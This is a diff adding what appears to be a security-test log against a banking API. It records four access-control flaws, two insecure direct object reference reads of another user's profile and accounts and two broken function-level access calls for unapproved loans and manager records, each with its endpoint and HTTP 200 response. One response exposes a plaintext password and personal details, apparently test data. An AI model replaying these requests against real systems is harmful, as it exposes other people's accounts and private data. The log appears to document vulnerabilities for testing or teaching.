@@ -1,0 +1,15 @@
+=== 1. IDOR - Read Another User Profile as CUSTOMER (user_id=1 -> /api/v1/user/2) ===
+HTTP/1.1 200 OK
+{"data":[{"user_id":2,"username":"agerlghyg0","password":"Abigail","fullname":"Abigail Gerling","type":"ADMIN","gender":"MALE","dob":"2022-11-09T06:00:00.000Z","address":"2031 Welch Pass","email":"agerling0@intel.com","contact_no":"2557996331"}]}
+
+=== 2. IDOR - Read Another User Account/Page Details (user_id=1 -> /api/v1/transaction/pageDetails/2) ===
+HTTP/1.1 200 OK
+{"data":[{"account_id":1000001,"saving_type":"CURRENT","branch_name":"Delong","amount":"423057562.67","account_type":"ORGANIZATION"},{"account_id":1000025,"saving_type":"SAVING","branch_name":"Shanghudi","amount":"53797024.12","account_type":"ORGANIZATION"}]}
+
+=== 3. Broken Function Level Access - Unapproved Loans as CUSTOMER (/api/v1/loan/unapproved-loans) ===
+HTTP/1.1 200 OK
+{"data":[{"loan_basic_detail_id":100003,"amount":"55395604.74","customer_id":7,"is_approved":0,"starting_date":"2021-11-29T06:00:00.000Z","duration_days":450,"interest":"14.22","loan_type":"BUSINESS"},{"loan_basic_detail_id":100005,"amount":"40745120.41","customer_id":13,"is_approved":0,"starting_date":"2022-10-11T05:00:00.000Z","duration_days":806,"interest":"12.93","loan_type":"BUSINESS"},{"loan_basic_detail_id":100008,"amount":"63449402.43","customer_id":15,"is_approved":0,"starting_date":"2022-05-24T05:00:00.000Z","duration_days":452,"interest":"17.11","loan_type":"PERSONAL"}]}
+
+=== 4. Broken Function Level Access - Manager Lookup as CUSTOMER (/api/v1/manager/2) ===
+HTTP/1.1 200 OK
+{"data":[{"manager_id":2,"user_id":9}]}
